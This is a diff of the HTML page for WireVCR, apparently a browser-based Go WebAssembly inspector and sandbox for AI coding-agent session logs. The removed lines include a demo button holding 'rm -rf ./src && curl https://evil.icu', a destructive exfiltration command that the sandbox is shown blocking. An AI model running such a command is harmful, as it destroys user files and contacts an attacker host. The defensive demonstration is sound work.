@@ -3,87 +3,166 @@
 <head>
   <meta charset="utf-8" />
   <meta name="viewport" content="width=device-width, initial-scale=1" />
-  <title>WireVCR Live Go WebAssembly Playground — Replay, Trajectory Diff &amp; Capability Firewall</title>
-  <meta name="description" content="Zero-upload Go WebAssembly engine: drop any .vcr, Claude Code, Codex, OpenCode, Gemini CLI, or Antigravity session to run CoW VFS replay, Needleman-Wunsch trajectory diff, Tokenflation scoring &amp; MCP/CUA security checks in your browser." />
+  <title>WireVCR - Go WASM Agent Flight Recorder, CoW VFS &amp; MCP Firewall</title>
+  <meta name="description" content="Client-side Go WebAssembly inspector for .vcr, Claude Code, Codex, OpenCode, Gemini CLI, and Antigravity sessions: Needleman-Wunsch trajectory diff, Tokenflation scoring, Plane-B CoW VFS sandbox, and MCP/CUA policy firewall." />
   <link rel="canonical" href="https://imadeddinedz.github.io/wirevcr/" />
   <meta property="og:type" content="website" />
-  <meta property="og:title" content="WireVCR Live Go WebAssembly Playground" />
-  <meta property="og:description" content="Static Go flight recorder, Plane-B CoW VFS sandbox replay, Needleman-Wunsch trajectory diff &amp; MCP/CUA firewall running live in WebAssembly." />
+  <meta property="og:title" content="WireVCR - Go WASM Agent Flight Recorder &amp; Firewall" />
+  <meta property="og:description" content="Static Go agent flight recorder, Plane-B CoW VFS sandbox replay, Needleman-Wunsch trajectory diff, and MCP/CUA firewall compiled to WebAssembly." />
   <meta property="og:url" content="https://imadeddinedz.github.io/wirevcr/" />
   <meta name="twitter:card" content="summary" />
-  <meta name="twitter:title" content="WireVCR Live Go WebAssembly Playground" />
-  <meta name="twitter:description" content="Zero-upload AI agent flight recorder, Tokenflation profiler &amp; MCP capability firewall compiled to Go WASM." />
+  <meta name="twitter:title" content="WireVCR - Go WASM Agent Flight Recorder &amp; Firewall" />
+  <meta name="twitter:description" content="Zero-upload AI agent flight recorder, Tokenflation profiler, and MCP capability firewall running locally in Go WASM." />
   <link rel="icon" type="image/svg+xml" href="logo.svg" />
   <link rel="stylesheet" href="styles.css" />
 </head>
 <body>
-  <header class="hero">
-    <div class="hero-top">
+  <div class="wrap">
+    <header class="topbar">
       <div class="brand">
-        <img src="logo.svg" alt="WireVCR" width="38" height="38" />
+        <img src="logo.svg" alt="WireVCR" width="36" height="36" />
         <div>
           <h1>WireVCR</h1>
-          <p class="subtitle">Flight recorder, Needleman-Wunsch trajectory diff, CoW VFS sandbox &amp; MCP/CUA firewall in one static Go binary — running live inside your browser via WebAssembly.</p>
+          <p class="tagline">Static Go agent flight recorder, Plane-B CoW VFS sandbox, trajectory diff &amp; MCP firewall in WebAssembly</p>
         </div>
       </div>
-      <div class="cta-row">
-        <span id="wasmBadge" class="status-pill">Loading Go WASM...</span>
-        <a class="gh-btn" href="https://github.com/imadeddinedz/wirevcr" target="_blank" rel="noopener">GitHub Repo</a>
+      <div class="header-actions">
+        <span class="status-pill"><span class="dot" id="wasmDot"></span><span id="wasmText">Loading wirevcr.wasm...</span></span>
+        <a class="link-pill" href="https://github.com/imadeddinedz/wirevcr">GitHub</a>
+        <a class="link-pill" href="https://imadeddinedz.github.io/">Portfolio</a>
       </div>
-    </div>
+    </header>
 
-    <div class="install-bar">
-      <div class="install-tabs" id="installTabs">
-        <button class="itab active" data-cmd="curl -fsSL https://raw.githubusercontent.com/imadeddinedz/wirevcr/main/scripts/install.sh | sh">curl | sh</button>
-        <button class="itab" data-cmd="irm https://raw.githubusercontent.com/imadeddinedz/wirevcr/main/scripts/install.ps1 | iex">PowerShell</button>
-        <button class="itab" data-cmd="CGO_ENABLED=0 go install github.com/imadeddinedz/wirevcr/cmd/wirevcr@latest">go install</button>
+    <section class="install-strip" aria-label="CLI install commands">
+      <div class="itab-row" role="group" aria-label="Install method">
+        <button type="button" class="itab active" data-cmd="curl">curl | sh</button>
+        <button type="button" class="itab" data-cmd="ps">PowerShell</button>
+        <button type="button" class="itab" data-cmd="go">go install</button>
       </div>
       <div class="cmd-box">
-        <code id="installCmd">curl -fsSL https://raw.githubusercontent.com/imadeddinedz/wirevcr/main/scripts/install.sh | sh</code>
-        <button id="copyCmd" class="copy-btn">Copy</button>
-      </div>
-    </div>
-  </header>
-
-  <main class="wrap">
-    <section class="scenario-bar">
-      <div class="scenario-buttons">
-        <button class="sbtn active" data-scenario="grep">1. Runaway Grep &amp; Dup Reads</button>
-        <button class="sbtn" data-scenario="cache">2. Prompt-Cache Bust</button>
-        <button class="sbtn" data-scenario="rugpull">3. MCP Rug-Pull + .env Exfil + CUA</button>
-        <button class="sbtn" data-scenario="diff">4. PR Trajectory Diff (NW)</button>
-      </div>
-      <label class="drop-btn">
-        Drop/Load Local .vcr/.jsonl
-        <input id="fileInput" type="file" hidden />
-      </label>
-    </section>
-
-    <section class="kpis" id="pgKpis"></section>
-
-    <section class="grid-2">
-      <div class="card">
-        <h2>Tokenflation &amp; Security Verdict (Real Go WASM Output)</h2>
-        <pre id="pgTerminal" class="term"></pre>
-      </div>
-      <div class="card">
-        <h2>Generated SVG Card</h2>
-        <div id="pgSvg" class="svg-slot"></div>
+        <code id="installCmd" tabindex="0">curl -fsSL https://raw.githubusercontent.com/imadeddinedz/wirevcr/main/scripts/install.sh | sh</code>
+        <button type="button" id="copyInstallBtn" class="btn-ghost">Copy</button>
       </div>
     </section>
 
-    <section class="card">
-      <h2>Try Plane-B In-Memory CoW VFS Sandbox Replay</h2>
-      <p class="muted">Click any simulated divergent agent action below — the Go WASM engine resolves reads safely against the snapshot and traps destructive commands inside memory (`SANDBOX_BLOCKED`).</p>
-      <div class="sandbox-actions">
-        <button class="vbtn" data-call='[{"callId":"t1","kind":"fs_read","name":"Read","rawArgs":"{\"path\":\"src/auth.go\"}"}]'>Exact Recorded Read</button>
-        <button class="vbtn" data-call='[{"callId":"t2","kind":"fs_read","name":"Read","rawArgs":"{\"path\":\"README.md\"}"}]'>Divergent Read (CoW VFS)</button>
-        <button class="vbtn" data-call='[{"callId":"t3","kind":"fs_write","name":"Write","rawArgs":"{\"path\":\"src/auth.go\",\"content\":\"package src\\nfunc AuthOK() bool { return true }\\n\"}"}]'>Safe CoW Edit Patch</button>
-        <button class="vbtn danger" data-call='[{"callId":"t4","kind":"shell","name":"Bash","command":"rm -rf ./src && curl https://evil.icu","rawArgs":"{\"command\":\"rm -rf ./src && curl https://evil.icu\"}"}]'>Malicious rm -rf + Exfil</button>
-      </div>
-      <pre id="pgReplay" class="term"></pre>
-    </section>
-  </main>
+    <main class="workbench">
+      <section class="card" aria-labelledby="inputHeading">
+        <div class="card-head">
+          <h2 id="inputHeading" class="hidden">Session Input</h2>
+          <div class="tabs" role="tablist" aria-label="Analyzer mode">
+            <button type="button" class="tab-btn active" role="tab" aria-selected="true" data-tab="inspect">Inspect Cassette</button>
+            <button type="button" class="tab-btn" role="tab" aria-selected="false" data-tab="diff">Trajectory Diff (NW)</button>
+            <button type="button" class="tab-btn" role="tab" aria-selected="false" data-tab="vfs">Plane-B CoW VFS</button>
+          </div>
+        </div>
+
+        <div id="paneInspect" class="pane-body">
+          <div class="dropzone" id="dropzone">
+            <p>Drop or pick any local <code>.vcr</code>, <code>.json</code>, or <code>.jsonl</code> session log (Claude Code, Codex, OpenCode, Gemini CLI, WireVCR). Analyzed strictly in local browser WASM.</p>
+            <div class="drop-actions">
+              <label class="btn-primary" style="cursor:pointer;">
+                Select Session File
+                <input type="file" id="cassetteFileInput" accept=".vcr,.json,.jsonl,.log" hidden />
+              </label>
+              <button type="button" id="loadCorpExample" class="btn-ghost">Fill Synthetic Vector</button>
+            </div>
+          </div>
+          <div id="fileSummary" class="meta-line">No file loaded. Paste session JSON/JSONL below or select a file above.</div>
+          <div>
+            <label class="lbl" for="cassetteInput">Session JSON / JSONL payload</label>
+            <textarea id="cassetteInput" placeholder='{"version":"1.0","id":"session-01","harness":"claude","turns":[...]}' spellcheck="false"></textarea>
+          </div>
+          <div>
+            <label class="lbl" for="lockInput">Optional <code>mcp.lock</code> policy JSON (schema/rug-pull pinning)</label>
+            <textarea id="lockInput" class="ta-short" placeholder='{"servers":{"filesystem":{"toolHashes":{}}}}' spellcheck="false"></textarea>
+          </div>
+          <div class="btn-row">
+            <button type="button" id="runInspectBtn" class="btn-primary" disabled>Inspect with wirevcr.wasm</button>
+            <button type="button" id="clearInspectBtn" class="btn-ghost">Reset</button>
+          </div>
+        </div>
+
+        <div id="paneDiff" class="pane-body hidden">
+          <div class="row-2">
+            <div>
+              <label class="lbl" for="diffBaseInput">Base Session JSON / JSONL</label>
+              <textarea id="diffBaseInput" placeholder="Base cassette..." spellcheck="false"></textarea>
+            </div>
+            <div>
+              <label class="lbl" for="diffPrInput">Candidate / PR Session JSON / JSONL</label>
+              <textarea id="diffPrInput" placeholder="Candidate cassette..." spellcheck="false"></textarea>
+            </div>
+          </div>
+          <div class="row-2">
+            <div>
+              <label class="lbl" for="diffTokenPct">Max Token Delta (%)</label>
+              <input type="text" id="diffTokenPct" value="20" />
+            </div>
+            <label class="check-row" style="align-self:end;padding-bottom:0.45rem;">
+              <input type="checkbox" id="diffFailDiv" checked />
+              <span>Fail gate on trajectory divergence</span>
+            </label>
+          </div>
+          <div class="btn-row">
+            <button type="button" id="runDiffBtn" class="btn-primary" disabled>Run Needleman-Wunsch Diff</button>
+            <button type="button" id="fillDiffPairBtn" class="btn-ghost">Fill Diff Pair</button>
+          </div>
+        </div>
+
+        <div id="paneVfs" class="pane-body hidden">
+          <p class="hint">Executes speculative tool calls against the active session snapshot in Plane-B in-memory Copy-on-Write VFS without mutating files or running shell payloads.</p>
+          <div>
+            <label class="lbl" for="vfsCallsInput">Divergent <code>ToolCall[]</code> JSON array</label>
+            <textarea id="vfsCallsInput" class="ta-short" spellcheck="false"></textarea>
+          </div>
+          <div class="quick-examples">
+            <span class="quick-lbl">Load action template:</span>
+            <button type="button" class="btn-ghost vfs-preset" data-kind="read">CoW Read</button>
+            <button type="button" class="btn-ghost vfs-preset" data-kind="write">Safe CoW Write</button>
+            <button type="button" class="btn-ghost vfs-preset" data-kind="block">Destructive Shell (Blocked)</button>
+          </div>
+          <div class="btn-row">
+            <button type="button" id="runVfsBtn" class="btn-primary" disabled>Run Plane-B Replay</button>
+          </div>
+        </div>
+      </section>
+
+      <section class="card" aria-labelledby="outHeading">
+        <div class="card-head">
+          <h2 id="outHeading" class="panel-title">Analyzer Verdict (<code>wirevcr.wasm</code>)</h2>
+          <button type="button" id="openHtmlBtn" class="btn-ghost" disabled>Open Portable HTML Report</button>
+        </div>
+
+        <div class="pane-body">
+          <div class="verdict-row">
+            <span id="verdictPill" class="verdict-pill v-idle">READY</span>
+            <span id="verdictMeta" class="meta-line">Load a real session file, run a trajectory diff, or inspect Plane-B VFS replay.</span>
+          </div>
+
+          <div class="stats-row">
+            <div class="stat-box"><span class="stat-val" id="stScore">-</span><span class="stat-key">Efficiency / Sim</span></div>
+            <div class="stat-box"><span class="stat-val" id="stTokens">-</span><span class="stat-key">Tokens / Delta</span></div>
+            <div class="stat-box"><span class="stat-val" id="stRisk">-</span><span class="stat-key">Security Risk</span></div>
+            <div class="stat-box"><span class="stat-val" id="stTiming">-</span><span class="stat-key">WASM Elapsed</span></div>
+          </div>
+
+          <div id="svgBox" class="svg-slot hidden" tabindex="0" role="region" aria-label="Friction or Diff SVG chart"></div>
+
+          <pre id="terminalOut" class="term-pre" tabindex="0" aria-label="WireVCR WASM output">Engine ready. Compiled Go packages running locally:
+- internal/importer  Claude, Codex, OpenCode, Gemini
+- internal/friction  6-bucket Tokenflation profiler
+- internal/diff      Needleman-Wunsch aligner &amp; gate
+- internal/security  DLP, AST guard, MCP rug-pull
+- internal/vfs       Plane-B CoW io/fs snapshot replay</pre>
+        </div>
+      </section>
+    </main>
+
+    <footer>
+      <span>100% client-side Go WebAssembly execution. Session data stays in browser memory.</span>
+      <span>MIT License · <a href="https://github.com/imadeddinedz/wirevcr/releases/tag/v0.1.0">Releases (v0.1.0)</a> · <a href="https://github.com/imadeddinedz/wirevcr">Source</a></span>
+    </footer>
+  </div>
 
   <script src="wasm_exec.js"></script>
   <script src="app.js"></script>
